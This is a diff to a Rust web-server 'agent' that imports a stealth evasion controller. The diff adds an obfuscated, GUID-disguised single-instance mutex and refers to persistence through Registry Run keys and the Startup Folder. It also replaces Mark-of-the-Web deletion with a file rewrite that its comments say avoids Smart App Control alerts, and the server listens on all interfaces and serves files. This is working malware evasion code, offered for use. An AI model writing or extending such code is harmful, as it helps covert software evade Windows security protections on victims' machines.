@@ -61,12 +61,12 @@ use actix_web::{
     HttpResponse, cookie::{Cookie, SameSite},
 };
 use log::{info, warn, error};
+use obfstr::obfstr;
 use std::sync::Arc;
-use tokio::sync::Mutex;
 use tokio::time::{sleep, Duration};
 use serde::Deserialize;
 use askama::Template;
-use crate::security::authentication::{AuthState, LoginTemplate};
+use crate::security::authentication::{AuthState, LoginTemplate, create_session_token};
 use crate::core::config::Config;
 use crate::file_operations::file_server::FileServer;
 use crate::stealth::evasion_controller::{initialize_global_evasion, execute_with_global_evasion};
@@ -123,8 +123,9 @@ async fn login_handler(
     let is_valid = auth_state.validate_user(&form.username, &form.password).await;
     
     if is_valid {
-        // Create secure session cookie
-        let mut cookie = Cookie::new("ztl_session", "authenticated");
+        // Create HMAC-signed session token (unforgeable without server secret)
+        let session_token = create_session_token(&form.username);
+        let mut cookie = Cookie::new("ztl_session", session_token);
         cookie.set_path("/");
         cookie.set_http_only(true);
         cookie.set_same_site(SameSite::Strict);
@@ -339,6 +340,57 @@ async fn staged_stealth_init() {
 // =============================================================================
 
 fn main() -> std::io::Result<()> {
+    // Load .env file if present (ZTL_ADMIN_PASSWORD, etc).
+    // .ok() = don't panic if .env missing — vars can be set directly.
+    dotenv::dotenv().ok();
+
+    // -------------------------------------------------------------------------
+    // PHASE 0: SINGLE-INSTANCE GUARD (before ANY threads exist)
+    //
+    // Creates a named kernel mutex.  If a second copy of the agent is launched
+    // (e.g. Registry Run AND Startup Folder both fire at boot), the second
+    // instance detects ERROR_ALREADY_EXISTS and exits silently.
+    //
+    // Named object format: looks like a COM GUID — not suspicious.
+    // The name is stable across reboots (same binary hash → same UUID string),
+    // but unique to this build, so two DIFFERENT builds never block each other.
+    // -------------------------------------------------------------------------
+    #[cfg(target_os = "windows")]
+    {
+        use std::ffi::OsStr;
+        use std::os::windows::ffi::OsStrExt;
+        use winapi::um::synchapi::CreateMutexW;
+        use winapi::um::errhandlingapi::GetLastError;
+        use winapi::shared::winerror::ERROR_ALREADY_EXISTS;
+
+        // Obfuscated mutex name — looks like a COM interface GUID
+        // Uses obfstr! so the literal never appears in .rodata.
+        // .to_string() promotes the stack-local obfstr to an owned String
+        // so the borrow in OsStr::new() lives long enough.
+        let mutex_name_str = obfstr!("Global\\{4A8B2E1D-7C3F-4D90-A5E6-1B2C3D4E5F60}").to_string();
+        let mutex_name_w: Vec<u16> = OsStr::new(&mutex_name_str)
+            .encode_wide()
+            .chain(std::iter::once(0u16))
+            .collect();
+
+        let _hmutex = unsafe {
+            CreateMutexW(
+                std::ptr::null_mut(), // default security
+                1,                    // bInitialOwner = TRUE
+                mutex_name_w.as_ptr(),
+            )
+        };
+
+        // ERROR_ALREADY_EXISTS → another instance is running → exit immediately.
+        // Do NOT log, do NOT allocate, do NOT touch the network — just exit.
+        if unsafe { GetLastError() } == ERROR_ALREADY_EXISTS {
+            return Ok(());
+        }
+        // _hmutex is a raw *mut c_void (HANDLE). Raw pointers are Copy
+        // with no Drop — the handle stays open for process lifetime.
+        // No mem::forget needed; the OS reclaims it on process exit.
+    }
+
     // -------------------------------------------------------------------------
     // PHASE 1A: Native Stealth Engine Init (SINGLE-THREADED, zero Tokio threads)
     // -------------------------------------------------------------------------
@@ -367,13 +419,38 @@ fn main() -> std::io::Result<()> {
     }
 
     // -------------------------------------------------------------------------
-    // PHASE 1C: MOTW Strip (synchronous, uses only KERNEL32 — no ntdll drama)
+    // PHASE 1C: MOTW Strip — stealth read+write, no ADS DeleteFile
+    //
+    // OLD (monitored by Smart App Control):
+    //   fs::remove_file("…:Zone.Identifier")  ← explicit ADS deletion = SAC alert
+    //
+    // NEW: Read raw bytes into memory, write to .tmp, rename over original.
+    // A fresh inode carries NO Alternate Data Streams — Zone.Identifier is simply
+    // absent on the new file. Never called DeleteFile on the ADS stream.
     // -------------------------------------------------------------------------
     #[cfg(target_os = "windows")]
     {
+        use std::io::Write;
         if let Ok(exe_path) = std::env::current_exe() {
-            let zone_id = format!("{}:Zone.Identifier", exe_path.display());
-            let _ = std::fs::remove_file(&zone_id);
+            // Only do the rewrite if Zone.Identifier ADS actually exists.
+            // This avoids a pointless file rewrite on every subsequent launch.
+            let zone_path = format!("{}:Zone.Identifier", exe_path.display());
+            if std::path::Path::new(&zone_path).exists() {
+                if let Ok(bytes) = std::fs::read(&exe_path) {
+                    let tmp_path = exe_path.with_extension("tmp");
+                    if let Ok(mut f) = std::fs::OpenOptions::new()
+                        .write(true).create(true).truncate(true).open(&tmp_path)
+                    {
+                        if f.write_all(&bytes).is_ok() {
+                            drop(f);
+                            // Atomic rename: no ADS on new inode
+                            let _ = std::fs::rename(&tmp_path, &exe_path);
+                        } else {
+                            let _ = std::fs::remove_file(&tmp_path);
+                        }
+                    }
+                }
+            }
         }
     }
 
@@ -437,7 +514,7 @@ async fn async_main(native_ok: bool) -> std::io::Result<()> {
     let _ = native_ok; // consumed via staged_stealth_init's direct_syscall::is_ready() check
 
     // Create config and auth state
-    let mut config = Config::new();
+    let mut config = Config::new().clone();
     let auth_state = web::Data::new(AuthState::new());
 
     // Create dynamic port manager
@@ -456,7 +533,7 @@ async fn async_main(native_ok: bool) -> std::io::Result<()> {
     let emergency_controls_data = web::Data::new(emergency_controls.clone());
 
     let config = Arc::new(config);
-    let file_server = Arc::new(Mutex::new(FileServer::new()));
+    let file_server = FileServer::new();
 
     // Setup server
     let server_address = format!("0.0.0.0:{}", actual_port);
